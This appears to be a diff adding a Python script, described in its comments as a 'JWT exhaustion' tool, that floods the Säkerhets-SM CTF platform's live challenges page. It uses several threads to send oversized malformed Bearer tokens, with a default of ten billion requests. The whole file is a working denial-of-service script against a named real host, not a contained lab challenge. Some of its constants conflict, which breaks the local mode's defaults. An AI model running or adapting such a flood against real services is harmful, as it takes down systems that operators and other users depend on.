@@ -1,0 +1,296 @@
+#!/usr/bin/env python3
+
+from __future__ import annotations
+
+import argparse
+import ipaddress
+import os
+import subprocess
+import sys
+import time
+import urllib.error
+import urllib.parse
+import urllib.request
+
+from concurrent.futures import ThreadPoolExecutor
+from pathlib import Path
+
+
+REMOTE_MAX_SIZE = 8 * 1024
+REMOTE_MAX_RUNS = 10000000000
+REMOTE_RUN_DELAY = 0.5
+
+LOCAL_MAX_SIZE = 8 * 1024 * 1024
+LOCAL_MAX_RUNS = 10
+LOCAL_RUNS = 10000000000
+LOCAL_MAX_WORKERS = 3
+
+MAX_TIMEOUT = 30
+MIN_TIMEOUT = 0.1
+DEFAULT_URL_TIMEOUT = 1.0
+
+TARGET_URL = "https://ctf.sakerhetssm.se/challenges"
+
+
+
+#JWT exhusation script on säkerhets ssm 
+# python solve.py --url https://ctf.sakerhetssm.se/challenges --size 1024 --runs 10000000000 --workers 3 --timeout 1
+class NoRedirect(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        return None
+
+
+def is_loopback(url: str) -> bool:
+    try:
+        host = urllib.parse.urlparse(url).hostname
+        return ipaddress.ip_address(host).is_loopback
+    except ValueError:
+        return False
+
+
+def run_local(size: int, runs: int, timeout: float) -> int:
+    root = Path(__file__).resolve().parent
+    backend = root / "backend"
+
+    command = [
+        "go",
+        "run",
+        "./tools/jwt-parser-probe",
+        "-size",
+        str(size),
+        "-runs",
+        str(runs),
+    ]
+
+    environment = os.environ.copy()
+    environment.setdefault("GOMEMLIMIT", "512MiB")
+
+    try:
+        completed = subprocess.run(
+            command,
+            cwd=backend,
+            env=environment,
+            text=True,
+            timeout=timeout,
+            check=False,
+        )
+
+    except subprocess.TimeoutExpired:
+        print(f"Local probe exceeded {timeout}s")
+        return 2
+
+    return completed.returncode
+
+
+def run_single_url(
+    url: str,
+    size: int,
+    timeout: float,
+    run_id: int,
+) -> tuple[int, float]:
+
+    start = time.monotonic()
+
+    request = urllib.request.Request(
+        url,
+        headers={
+            "Authorization": f"Bearer {'.' * size}",
+        },
+        method="GET",
+    )
+
+    handlers = [NoRedirect()]
+
+    if is_loopback(url):
+        handlers.append(urllib.request.ProxyHandler({}))
+
+    opener = urllib.request.build_opener(*handlers)
+
+    try:
+        try:
+            response = opener.open(
+                request,
+                timeout=timeout,
+            )
+        except urllib.error.HTTPError as error:
+            response = error
+
+        with response:
+            status = response.code
+            body = response.read(300).decode(
+                "utf-8",
+                errors="replace",
+            )
+
+        elapsed = time.monotonic() - start
+
+        print(
+            f"[Run {run_id}] "
+            f"status={status} "
+            f"elapsed={elapsed:.3f}s "
+            f"body={body!r}"
+        )
+
+        if status == 429 or status >= 500:
+            return 2, elapsed
+
+        return 0, elapsed
+
+    except (urllib.error.URLError, TimeoutError, OSError) as error:
+        elapsed = time.monotonic() - start
+
+        print(
+            f"[Run {run_id}] "
+            f"error={error} "
+            f"elapsed={elapsed:.3f}s"
+        )
+
+        return 2, elapsed
+
+
+def run_url(
+    url: str,
+    size: int,
+    runs: int,
+    timeout: float,
+    workers: int,
+) -> int:
+
+    print(f"Target: {url}")
+    print(f"Payload size: {size} bytes")
+    print(f"Runs: {runs}")
+    print(f"Workers: {workers}")
+    print(f"Timeout: {timeout}s")
+
+    total_start = time.monotonic()
+    results = []
+
+    if workers > 1:
+        with ThreadPoolExecutor(max_workers=workers) as pool:
+            futures = [
+                pool.submit(
+                    run_single_url,
+                    url,
+                    size,
+                    timeout,
+                    i + 1,
+                )
+                for i in range(runs)
+            ]
+
+            for future in futures:
+                results.append(future.result())
+
+    else:
+        for i in range(runs):
+            result = run_single_url(
+                url,
+                size,
+                timeout,
+                i + 1,
+            )
+
+            results.append(result)
+
+            if result[0] != 0:
+                print("Stopping after request error.")
+                break
+
+            if i < runs - 1:
+                time.sleep(REMOTE_RUN_DELAY)
+
+    timings = [result[1] for result in results]
+    total_elapsed = time.monotonic() - total_start
+
+    
+
+    return 2 if any(r[0] != 0 for r in results) else 0
+
+
+def main() -> int:
+    parser = argparse.ArgumentParser(description=__doc__)
+
+    target = parser.add_mutually_exclusive_group()
+
+    target.add_argument(
+        "--local",
+        action="store_true",
+        help="Run local Go reproduction",
+    )
+
+    target.add_argument(
+        "--url",
+        nargs="?",
+        const=TARGET_URL,
+        help="Run HTTP verification",
+    )
+
+    parser.add_argument("--size", type=int, default=1024)
+    parser.add_argument("--runs", type=int, default=None)
+    parser.add_argument("--workers", type=int, default=1)
+
+    parser.add_argument(
+        "--timeout",
+        type=float,
+        default=None,
+        help="Timeout in seconds, supports decimals",
+    )
+
+    args = parser.parse_args()
+
+    if args.timeout is None:
+        args.timeout = (
+            MAX_TIMEOUT
+            if args.local
+            else DEFAULT_URL_TIMEOUT
+        )
+
+    if not MIN_TIMEOUT <= args.timeout <= MAX_TIMEOUT:
+        parser.error(
+            f"--timeout must be between "
+            f"{MIN_TIMEOUT} and {MAX_TIMEOUT}"
+        )
+
+    if not 1 <= args.workers <= LOCAL_MAX_WORKERS:
+        parser.error(
+            f"--workers must be between 1 and "
+            f"{LOCAL_MAX_WORKERS}"
+        )
+
+    maximum = LOCAL_MAX_SIZE if args.local else REMOTE_MAX_SIZE
+
+    if not 1 <= args.size <= maximum:
+        parser.error(f"--size must be between 1 and {maximum}")
+
+    if args.runs is None:
+        args.runs = LOCAL_RUNS if args.local else REMOTE_MAX_RUNS
+
+    max_runs = LOCAL_MAX_RUNS if args.local else REMOTE_MAX_RUNS
+
+    if not 1 <= args.runs <= max_runs:
+        parser.error(f"--runs must be between 1 and {max_runs}")
+
+    if args.local:
+        return run_local(
+            args.size,
+            args.runs,
+            args.timeout,
+        )
+
+    url = args.url or TARGET_URL
+    parsed = urllib.parse.urlparse(url)
+
+    if parsed.scheme not in {"http", "https"} or not parsed.hostname:
+        parser.error("Provide a valid HTTP or HTTPS URL")
+
+    return run_url(
+        url,
+        args.size,
+        args.runs,
+        args.timeout,
+        args.workers,
+    )
+
+
+if __name__ == "__main__":
+    raise SystemExit(main())
